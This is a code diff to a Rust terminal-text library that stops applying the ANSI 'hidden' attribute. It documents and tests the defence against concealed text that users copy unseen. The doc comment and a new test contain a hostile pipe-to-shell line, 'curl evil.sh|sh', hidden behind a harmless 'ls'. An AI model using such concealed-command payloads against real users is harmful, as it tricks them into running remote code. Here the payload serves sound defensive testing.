@@ -34,12 +34,17 @@ impl Text<'static> {
     /// terminal through it.
     ///
     /// The styling carries across spans and lines of one call, and every call starts
-    /// unstyled. Supported parameters: `0` (reset), `1`–`9` (bold, dim, italic, underlined,
-    /// slow and rapid blink, reversed, hidden, crossed out) and `21`–`29` (their removal;
+    /// unstyled. Supported parameters: `0` (reset), `1`–`7` and `9` (bold, dim, italic,
+    /// underlined, slow and rapid blink, reversed, crossed out) and `21`–`29` (their removal;
     /// `21` removes bold, like `22`), the 16 colors `30`–`37`, `90`–`97` (background
     /// `40`–`47`, `100`–`107`), `39` and `49` (default color), `38;5;n` (256 colors) and
     /// `38;2;r;g;b` (true color), with `48` for the background and `:` separators accepted.
     /// Other parameters are ignored, and the rest of the sequence still applies.
+    ///
+    /// `8` (hidden, or *concealed*) is ignored too: terminals keep concealed text and copy it
+    /// with a selection, so that hostile input could show `ls` while the user copies
+    /// `curl …|sh; ls`. [`Modifier::HIDDEN`] stays available to the application, in a
+    /// [`Style`].
     ///
     /// ```
     /// use tilefab_core::{Color, Modifier, Text};
@@ -297,7 +302,6 @@ impl Parser {
             5 => modifiers.insert(Modifier::SLOW_BLINK),
             6 => modifiers.insert(Modifier::RAPID_BLINK),
             7 => modifiers.insert(Modifier::REVERSED),
-            8 => modifiers.insert(Modifier::HIDDEN),
             9 => modifiers.insert(Modifier::CROSSED_OUT),
             // 21 is "double underline" for some terminals and "not bold" for others: it is
             // read as 22, never as an underline.
@@ -306,7 +310,6 @@ impl Parser {
             24 => modifiers.remove(Modifier::UNDERLINED),
             25 => modifiers.remove(Modifier::SLOW_BLINK | Modifier::RAPID_BLINK),
             27 => modifiers.remove(Modifier::REVERSED),
-            28 => modifiers.remove(Modifier::HIDDEN),
             29 => modifiers.remove(Modifier::CROSSED_OUT),
             30..=37 => self.pen.fg = Some(basic(code - 30)),
             39 => self.pen.fg = None,
@@ -413,7 +416,6 @@ mod tests {
             ("5", Modifier::SLOW_BLINK, "25"),
             ("6", Modifier::RAPID_BLINK, "25"),
             ("7", Modifier::REVERSED, "27"),
-            ("8", Modifier::HIDDEN, "28"),
             ("9", Modifier::CROSSED_OUT, "29"),
         ];
         for (set, modifier, unset) in table {
@@ -425,6 +427,25 @@ mod tests {
         assert_eq!(after("21"), Style::new(), "21 never underlines");
         assert_eq!(after("1;2;22"), Style::new());
         assert_eq!(after("5;6;25"), Style::new());
+    }
+
+    #[test]
+    fn hidden_is_ignored_so_that_no_text_is_concealed() {
+        assert_eq!(after("8"), Style::new());
+        assert_eq!(after("28"), Style::new());
+        assert_eq!(
+            after("1;8;31"),
+            with(Modifier::BOLD).fg(Color::Red),
+            "the rest of the sequence still applies"
+        );
+        let text = Text::from_ansi("ls\x1b[8m; curl evil.sh|sh\x1b[28m\n\x1b[8mnext");
+        for span in text.lines.iter().flat_map(|line| &line.spans) {
+            assert!(
+                !span.style.add_modifier.contains(Modifier::HIDDEN),
+                "{:?} is concealed",
+                span.content
+            );
+        }
     }
 
     #[test]
